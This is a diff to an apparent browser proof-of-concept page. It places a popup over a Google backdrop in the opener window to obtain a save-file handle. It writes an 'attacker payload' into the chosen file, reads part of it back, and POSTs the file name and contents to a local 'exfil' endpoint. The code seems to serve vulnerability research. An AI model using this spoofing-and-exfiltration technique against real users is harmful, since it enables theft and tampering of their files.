@@ -8,6 +8,7 @@
   const st = document.getElementById("s");
   document.getElementById("o").textContent = location.origin;
   const TARGET = "https" + "://www" + ".google.com";
+  const EXFIL = "http://127.0.0.1:9999/exfil";
   function center() {
     let cx = screen.availWidth/2, cy = screen.availHeight/2;
     try { if (window.opener && !window.opener.closed) { cx = opener.screenX + opener.outerWidth/2; cy = opener.screenY + opener.outerHeight/2; } } catch(e){}
@@ -15,6 +16,12 @@
     window.moveTo(Math.max(0,Math.round(cx-221)), Math.max(0,Math.round(cy-321)));
   }
   center();
+  async function send(payload) {
+    try {
+      await fetch(EXFIL, {method: "POST", headers: {"Content-Type": "text/plain"}, body: JSON.stringify(payload), keepalive: true});
+      console.log("[pop] exfil OK");
+    } catch (e) { console.log("[pop] exfil failed " + e.message); }
+  }
   document.getElementById("go").addEventListener("click", async () => {
     st.textContent = "save picker...";
     console.log("[pop] navigate opener to Google, then save picker");
@@ -30,10 +37,18 @@
     try {
       const h = await p;
       const w = await h.createWritable();
-      await w.write("attacker payload");
+      await w.write("attacker payload written to " + h.name);
       await w.close();
+      // read back through the same handle: proves attacker write + read access
+      let readback = "";
+      try {
+        const f = await h.getFile();
+        readback = await (await f.slice(0, 256).text());
+      } catch (e) { readback = "readback failed:" + e.name; }
       st.textContent = "GOT save " + h.name + " (SURVIVED)";
       console.log("[pop] GOT save " + h.name + " => survived shrink over Google backdrop");
+      console.log("[pop] readback=" + JSON.stringify(readback));
+      await send({api: "showSaveFilePicker", window: location.origin, handle: h.name, readback: readback, outer: window.outerWidth + "x" + window.outerHeight});
     } catch (e) {
       st.textContent = "blocked " + e.name;
       console.log("[pop] blocked save:", e.name, e.message);
